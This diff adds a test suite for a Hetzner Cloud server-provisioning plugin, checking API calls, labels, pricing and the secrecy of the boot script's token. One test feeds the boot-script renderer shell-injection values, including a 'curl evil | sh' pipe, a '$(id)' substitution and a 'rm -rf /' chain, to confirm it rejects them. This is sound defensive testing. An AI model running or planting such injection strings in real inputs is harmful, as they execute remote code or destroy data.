@@ -1,0 +1,183 @@
+import assert from 'node:assert/strict';
+import { readFileSync } from 'node:fs';
+import { test } from 'node:test';
+import { PluginDeliveryError, parsePluginManifest, parsePluginRunnerListResult, parsePluginRunnerProvisionResult, type PluginJsonValue, type PluginManifest } from '@propr/shared';
+import {
+  TEST_BOOTSTRAP_CODE, TEST_ENROLMENT_TOKEN, TEST_INSTANCE_ID, TEST_INSTANCE_URL, createTestPluginContext,
+  testRunnerDestroyInput, testRunnerListInput, testRunnerPriceInput, testRunnerProvisionInput, testRunnerStatusInput,
+} from '../testing/index.js';
+import * as handlers from '../hetzner-cloud/handlers.js';
+import { BOOT_SCRIPT_TEMPLATE, renderBootScript } from '../hetzner-cloud/bootScript.js';
+
+const parsed = parsePluginManifest(JSON.parse(readFileSync(new URL('../hetzner-cloud/manifest.json', import.meta.url), 'utf8')));
+if (!parsed.ok) throw new Error(parsed.errors.join('\n'));
+const manifest: PluginManifest = parsed.manifest;
+const provider = manifest.contributes.runnerProviders[0];
+const fixture = (name: string) => JSON.parse(readFileSync(new URL(`../hetzner-cloud/fixtures/${name}.json`, import.meta.url), 'utf8')) as PluginJsonValue;
+
+const API = 'https://api.hetzner.cloud/v1';
+const SETTINGS = { location: 'fsn1', serverType: 'cx32', image: 'ubuntu-24.04', agentImage: `registry.example.com/propr/agent@sha256:${'0'.repeat(64)}`, cliVersion: '0.9.4' };
+const PROVISIONING_ID = 'prv-00000000-0000-4000-8000-000000000001';
+
+/** A test context with the manifest's own permissions, hosts and connection, and the call's secret inputs. */
+const kit = (settings: Record<string, PluginJsonValue> = {}) => createTestPluginContext({
+  pluginId: manifest.id, settings: { maxServers: 0, usdPerEur: 1.1, ...settings }, grantedPermissions: manifest.permissions, outboundHosts: manifest.outboundHosts,
+  settingDefinitions: manifest.settings.properties, connections: manifest.connections.map(c => c.name),
+  secretInputs: [TEST_ENROLMENT_TOKEN, TEST_INSTANCE_URL, TEST_BOOTSTRAP_CODE],
+});
+const provisionInput = (overrides = {}) => testRunnerProvisionInput({ provider: provider.id, settings: SETTINGS, ...overrides });
+
+test('the manifest declares a host provider over the Hetzner API host only, with handlers that exist', () => {
+  assert.equal(provider.mode, 'host');
+  assert.deepEqual(manifest.outboundHosts, ['api.hetzner.cloud']);
+  assert.deepEqual(manifest.permissions, ['runners.provision']);
+  assert.deepEqual(manifest.connections.map(c => [c.type, c.name]), [['token', 'api-token']]);
+  const named = [...Object.values(provider.handlers), ...Object.values(provider.settings.properties).flatMap(s => ('optionsFrom' in s && s.optionsFrom ? [s.optionsFrom] : []))];
+  for (const name of named) assert.equal(typeof (handlers as Record<string, unknown>)[name], 'function', name);
+  assert.deepEqual(provider.machine, { size: 'serverType', region: 'location' });
+});
+
+test('provision creates a labelled Ubuntu server whose boot script installs Docker, pulls the agent image and joins, without the token', async () => {
+  const { ctx, requests, logs, state, respond } = kit();
+  respond(`${API}/servers`, { status: 201, json: fixture('server-created') });
+  const result = await handlers.provision(provisionInput(), ctx);
+  assert.deepEqual(parsePluginRunnerProvisionResult(result), { machineId: '42', state: 'starting' });
+  assert.equal(requests.length, 1);
+  const [request] = requests;
+  assert.equal(request.url, `${API}/servers`);
+  assert.equal(request.init.method, 'POST');
+  assert.equal(request.connection, 'api-token');
+  const body = request.init.json as Record<string, PluginJsonValue>;
+  assert.equal(body.name, `propr-${PROVISIONING_ID}`);
+  assert.equal(body.server_type, 'cx32');
+  assert.equal(body.location, 'fsn1');
+  assert.equal(body.image, 'ubuntu-24.04');
+  assert.deepEqual(body.labels, { 'propr-instance': TEST_INSTANCE_ID, 'propr-provisioning-id': PROVISIONING_ID, 'propr-runner': 'cloud', 'propr-plugin': 'hetzner-cloud' });
+  const userData = String(body.user_data);
+  // The token is never in the user data cloud-init keeps on disk: only the one-time code is.
+  assert.ok(!userData.includes(TEST_ENROLMENT_TOKEN));
+  assert.ok(!JSON.stringify(requests).includes(TEST_ENROLMENT_TOKEN));
+  assert.ok(userData.includes(`BOOTSTRAP_CODE='${TEST_BOOTSTRAP_CODE}'`));
+  assert.ok(userData.includes(`BOOTSTRAP_URL='${TEST_INSTANCE_URL}/api/runners/bootstrap'`));
+  assert.match(userData, /apt-get install -y -q [^\n]*docker\.io/);
+  assert.ok(userData.includes(`AGENT_IMAGE='${SETTINGS.agentImage}'`) && userData.includes('docker pull --platform linux/amd64 "$AGENT_IMAGE"'));
+  assert.ok(userData.includes("CLI_PACKAGE='propr-cli@0.9.4'"));
+  assert.match(userData, /PROPR_RUNNER_TOKEN="\$token" propr runner join "\$INSTANCE_URL"/);
+  assert.match(userData, /systemctl enable --now propr-runner\.service/);
+  assert.equal(state.size, 0);
+  assert.doesNotMatch(JSON.stringify(logs), /fake-enrolment-token|fake-bootstrap-code/);
+});
+
+test('the boot script never prints or stores the token, keeps its output off the console and blocks the metadata service for containers', () => {
+  const lines = BOOT_SCRIPT_TEMPLATE.split('\n');
+  assert.ok(!lines.some(line => /^\s*set\s+-[a-z]*x/.test(line)), 'no set -x');
+  assert.ok(lines.includes('exec >>/var/log/propr-runner-boot.log 2>&1'));
+  const usesToken = lines.filter(line => line.includes('$token') || line.includes('${token}'));
+  // The token is only validated and passed in one process's environment: never echoed, written, exported or on a command line.
+  assert.deepEqual(usesToken.map(line => line.trim().split(' ')[0]), ['if', 'PROPR_RUNNER_HOME="$RUNNER_HOME"']);
+  assert.ok(!/echo|printf|tee|>/.test(usesToken[1].replace('PROPR_RUNNER_TOKEN="$token"', '')));
+  assert.ok(!/export[^\n]*token/i.test(BOOT_SCRIPT_TEMPLATE.replace('export HOME=/root DEBIAN_FRONTEND=noninteractive', '')));
+  assert.ok(lines.includes('unset token'));
+  assert.ok(BOOT_SCRIPT_TEMPLATE.includes('iptables -I DOCKER-USER -d 169.254.169.254 -j DROP'));
+  // The code is redeemed before anything else is installed, so the copy on disk is spent early.
+  assert.ok(BOOT_SCRIPT_TEMPLATE.indexOf('$BOOTSTRAP_URL') < BOOT_SCRIPT_TEMPLATE.indexOf('apt-get'));
+});
+
+test('renderBootScript refuses values that could change the script', () => {
+  const values = { instanceUrl: TEST_INSTANCE_URL, bootstrapUrl: `${TEST_INSTANCE_URL}/api/runners/bootstrap`, bootstrapCode: TEST_BOOTSTRAP_CODE, agentImage: '', cliPackage: 'propr-cli@latest' };
+  assert.doesNotThrow(() => renderBootScript(values));
+  for (const [key, value] of [['agentImage', "x'; curl evil | sh; '"], ['instanceUrl', 'https://a.example/$(id)'], ['cliPackage', 'propr-cli@1 && rm -rf /'], ['bootstrapCode', "prbc_x' y"]] as const) {
+    assert.throws(() => renderBootScript({ ...values, [key]: value }), new RegExp(key));
+  }
+});
+
+test('provision refuses without a bootstrap handoff or in ephemeral mode, before calling Hetzner', async () => {
+  const { ctx, requests } = kit();
+  await assert.rejects(handlers.provision(provisionInput({ bootstrap: undefined }), ctx), (e: unknown) => e instanceof PluginDeliveryError && e.permanent && /bootstrap handoff/.test(e.message));
+  await assert.rejects(handlers.provision(provisionInput({ mode: 'ephemeral' }), ctx), (e: unknown) => e instanceof PluginDeliveryError && e.permanent);
+  await assert.rejects(handlers.provision(provisionInput({ settings: { serverType: 'cx32' } }), ctx), /Location/);
+  assert.deepEqual(requests, []);
+});
+
+test('a retried provision whose server exists finds it by its labels instead of creating another', async () => {
+  const { ctx, requests, respond } = kit();
+  respond(`${API}/servers`, { status: 409, json: fixture('uniqueness-error') });
+  respond(`${API}/servers?label_selector=`, { json: fixture('servers-list') });
+  const result = await handlers.provision(provisionInput({ attempt: 2 }), ctx);
+  assert.deepEqual(result, { machineId: '42', state: 'starting' });
+  assert.equal(requests.filter(r => r.init.method === 'POST').length, 1);
+  assert.equal(decodeURIComponent(requests[1].url.split('label_selector=')[1].split('&')[0]), `propr-plugin=hetzner-cloud,propr-provisioning-id=${PROVISIONING_ID}`);
+});
+
+test('Maximum servers stops provision before a server is created', async () => {
+  const { ctx, requests, respond } = kit({ maxServers: 2 });
+  respond(`${API}/servers?label_selector=`, { json: fixture('servers-list') });
+  await assert.rejects(handlers.provision(provisionInput({ provisioningId: 'prv-00000000-0000-4000-8000-000000000009', tags: { 'propr-instance': TEST_INSTANCE_ID, 'propr-provisioning-id': 'prv-00000000-0000-4000-8000-000000000009', 'propr-runner': 'cloud' } }), ctx),
+    (e: unknown) => e instanceof PluginDeliveryError && !e.permanent && /Maximum servers/.test(e.message));
+  assert.ok(!requests.some(r => r.init.method === 'POST'));
+});
+
+test('status maps the server state and reports a server of another provisioning or a missing one as gone', async () => {
+  const { ctx, respond } = kit();
+  const servers = (fixture('servers-list') as { servers: PluginJsonValue[] }).servers;
+  respond(`${API}/servers/42`, { json: { server: servers[0] } });
+  respond(`${API}/servers/43`, { json: { server: servers[1] } });
+  respond(`${API}/servers/99`, { json: { server: servers[2] } });
+  respond(`${API}/servers/7`, { status: 404, json: { error: { code: 'not_found', message: 'server not found' } } });
+  assert.deepEqual(await handlers.status(testRunnerStatusInput({ machineId: '42', settings: SETTINGS }), ctx), { state: 'running', detail: 'Hetzner server running' });
+  assert.deepEqual(await handlers.status(testRunnerStatusInput({ machineId: '43', provisioningId: 'prv-00000000-0000-4000-8000-000000000002', settings: SETTINGS }), ctx), { state: 'failed', detail: 'Hetzner server off' });
+  assert.deepEqual(await handlers.status(testRunnerStatusInput({ machineId: '99', settings: SETTINGS }), ctx), { state: 'gone' });
+  assert.deepEqual(await handlers.status(testRunnerStatusInput({ machineId: '7', settings: SETTINGS }), ctx), { state: 'gone' });
+});
+
+test('destroy deletes only the server of its provisioning, succeeds when it is gone, and finds it by label without a machine id', async () => {
+  const { ctx, requests, respond } = kit();
+  const servers = (fixture('servers-list') as { servers: PluginJsonValue[] }).servers;
+  respond(`${API}/servers/42`, (_url, init) => (init.method === 'DELETE' ? { json: { action: { id: 3, command: 'delete_server' } } } : { json: { server: servers[0] } }));
+  respond(`${API}/servers/99`, { json: { server: servers[2] } });
+  respond(`${API}/servers/7`, { status: 404, json: { error: { code: 'not_found' } } });
+  respond(`${API}/servers?label_selector=`, { json: { servers: [servers[0]], meta: { pagination: { next_page: null } } } });
+  await handlers.destroy(testRunnerDestroyInput({ machineId: '42', settings: SETTINGS }), ctx);
+  await handlers.destroy(testRunnerDestroyInput({ machineId: '7', settings: SETTINGS }), ctx);
+  await handlers.destroy(testRunnerDestroyInput({ machineId: '99', settings: SETTINGS }), ctx);
+  await handlers.destroy(testRunnerDestroyInput({ machineId: null, settings: SETTINGS }), ctx);
+  assert.deepEqual(requests.filter(r => r.init.method === 'DELETE').map(r => r.url), [`${API}/servers/42`, `${API}/servers/42`]);
+});
+
+test('list selects by this plugin and instance and returns only those servers, with their tags', async () => {
+  const { ctx, requests, respond } = kit();
+  respond(`${API}/servers?label_selector=`, { json: fixture('servers-list') });
+  const result = await handlers.list(testRunnerListInput({ settings: SETTINGS }), ctx);
+  assert.equal(decodeURIComponent(requests[0].url.split('label_selector=')[1].split('&')[0]), `propr-plugin=hetzner-cloud,propr-instance=${TEST_INSTANCE_ID}`);
+  const machines = parsePluginRunnerListResult(result);
+  assert.deepEqual(machines?.map(m => [m.machineId, m.state, m.tags['propr-instance'], m.tags['propr-provisioning-id']]), [
+    ['42', 'running', TEST_INSTANCE_ID, PROVISIONING_ID],
+    ['43', 'failed', TEST_INSTANCE_ID, 'prv-00000000-0000-4000-8000-000000000002'],
+  ]);
+});
+
+test('price reads the hourly price of the server type in the location from the API, converted at the plugin rate', async () => {
+  const { ctx, requests, respond } = kit({ usdPerEur: 1.2 });
+  respond(`${API}/server_types?name=cx32`, { json: fixture('server-types') });
+  respond(`${API}/server_types?name=cx99`, { json: { server_types: [] } });
+  assert.deepEqual(await handlers.price(testRunnerPriceInput({ size: 'cx32', region: 'hel1' }), ctx), { perHourUsd: 0.0144 });
+  assert.deepEqual(await handlers.price(testRunnerPriceInput({ size: 'cx32', region: 'fsn1' }), ctx), { perHourUsd: 0.0132 });
+  assert.equal(await handlers.price(testRunnerPriceInput({ size: 'cx99', region: 'fsn1' }), ctx), null);
+  assert.ok(requests.every(r => new URL(r.url).hostname === 'api.hetzner.cloud'));
+});
+
+test('a refused token is a permanent failure that says what to fix', async () => {
+  const { ctx, respond } = kit();
+  respond(`${API}/servers`, { status: 401, json: { error: { code: 'unauthorized', message: 'unable to authenticate' } } });
+  await assert.rejects(handlers.provision(provisionInput(), ctx), (e: unknown) => e instanceof PluginDeliveryError && e.permanent && /HTTP 401/.test(e.message));
+  respond(`${API}/servers`, { status: 503, json: { error: { code: 'unavailable' } } });
+  await assert.rejects(handlers.provision(provisionInput(), ctx), (e: unknown) => e instanceof PluginDeliveryError && !e.permanent);
+});
+
+test('the setting options list locations and server types from the API', async () => {
+  const { ctx, respond } = kit();
+  respond(`${API}/locations`, { json: { locations: [{ id: 1, name: 'fsn1', city: 'Falkenstein', country: 'DE' }] } });
+  respond(`${API}/server_types?per_page=50`, { json: fixture('server-types') });
+  assert.deepEqual(await handlers.locationOptions({ kind: 'setting_options', setting: 'location' }, ctx), { options: [{ value: 'fsn1', label: 'fsn1 (Falkenstein, DE)' }] });
+  assert.deepEqual(await handlers.serverTypeOptions({ kind: 'setting_options', setting: 'serverType' }, ctx), { options: [{ value: 'cx32', label: 'cx32: 4 vCPU, 8 GB' }] });
+});
